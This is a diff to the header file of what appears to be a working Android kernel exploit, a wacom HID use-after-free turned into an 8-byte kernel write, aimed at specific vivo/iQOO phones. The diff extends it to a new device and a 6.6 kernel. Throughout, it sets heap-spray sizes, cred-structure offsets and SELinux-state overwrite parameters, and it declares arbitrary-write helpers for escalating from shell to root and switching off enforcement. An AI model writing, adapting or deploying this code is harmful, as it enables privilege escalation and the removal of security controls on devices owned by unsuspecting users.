@@ -1,8 +1,8 @@
 /*
  * CVE-2026-99491 - wacom HID sibling touch_input UAF -> 8-byte kernel write.
  *
- * Target : vivo/iQOO PD2352 (Z9 Turbo / Z9 Turbo Endurance)
- * Kernel : 6.1.57 / 6.1.124 / 6.1.145, one profile each
+ * Target : vivo/iQOO PD2352 (Z9 Turbo) and PD2507 (Z10 Turbo+)
+ * Kernel : 6.1.57 / 6.1.124 / 6.1.145 / 6.6.127, one profile each
  * SELinux: Enforcing, entered as u:r:shell:s0 uid 2000
  *
  * Structure follows timer-native: one small header, one target-<release>.h,
@@ -54,15 +54,46 @@
 #define NAME_TOUCH "wacom-pair-touch"
 #define NAME_PAD "wacom-pair-pad"
 
-/* input_dev is kmalloc-2k: sizeof=1616, the slab hands out 2048.  The spray
+/* input_dev is kmalloc-2k, so the slab hands out 2048.  The per-target header
+ * sets the exact sizeof for its kernel (1616 on 6.1, 1632 on 6.6); the spray
  * payload is 1664 bytes so its kmalloc()-2048 object fills the freed chunk.
  * These two numbers are the oracle keys: nothing else in this window
- * allocates 1616 and 2048 at the same call site. */
+ * allocates the input_dev size and 2048 at the same call site. */
+#ifndef DEV_ALLOC_REQ
 #define DEV_ALLOC_REQ 1616ULL
+#endif
+#ifndef DEV_ALLOC_SIZE
 #define DEV_ALLOC_SIZE 2048ULL
+#endif
+#ifndef SPRAY_LEN
 #define SPRAY_LEN 1664UL
+#endif
 #define SPRAY_DEFAULT 4096
 #define SPRAY_PAIRS 24
+
+/* securebits is the one cred field the 6.1 profiles do not define; 6.6 moved
+ * it from 0x24 to 0x28, so target-6.6.127.h overrides this. */
+#ifndef CRED_SECUREBITS
+#define CRED_SECUREBITS 0x24U
+#endif
+
+/* SELinux window shape.  On 6.1 a zero word at selinux_state-7 ends exactly
+ * on enforcing; checkreqprot and initialized (+2) are outside the store and
+ * stay untouched, so initialized remains 1.  On 6.6 checkreqprot is gone and
+ * initialized moved to +1, whose bit 0 is the "policy loaded" check; the
+ * target therefore uses the EV_PWR chain to write a custom word at state-1. */
+#ifndef SELINUX_WINDOW_BACK
+#define SELINUX_WINDOW_BACK 7
+#endif
+#ifndef SELINUX_WINDOW_SYN_ZERO
+#define SELINUX_WINDOW_SYN_ZERO 1
+#endif
+#ifndef SELINUX_WINDOW_VIA_CHAIN
+#define SELINUX_WINDOW_VIA_CHAIN 0
+#endif
+#ifndef SELINUX_WINDOW_CODE
+#define SELINUX_WINDOW_CODE 0x0001U
+#endif
 
 #define CHILD_HELLO 0x52445931
 #define CHILD_MAGIC 0x50474552
@@ -92,7 +123,10 @@ struct child_report {
 
 int chain_anchor_create(int *fd_out, unsigned long long *base_out);
 int chain_fill_anchor(int fd, unsigned long long base,
-                      unsigned long long slide, unsigned long long target);
+                      unsigned long long slide, unsigned long long target,
+                      unsigned int code, unsigned int value);
+int chain_store_word(unsigned long long target, unsigned int code,
+                     unsigned int value, unsigned long long slide, int spray);
 int chain_set_bset(unsigned long long cred, unsigned long long slide, int spray);
 
 /* How long a uhid device may take to bind.  The input_dev is allocated by
@@ -207,5 +241,6 @@ void safemode_disable(void);
 
 /* selinux.c */
 int selinux_window_target(unsigned long long slide, unsigned long long *out);
+int selinux_window_store(unsigned long long slide, int spray);
 
 #endif /* WACOM99491_H */
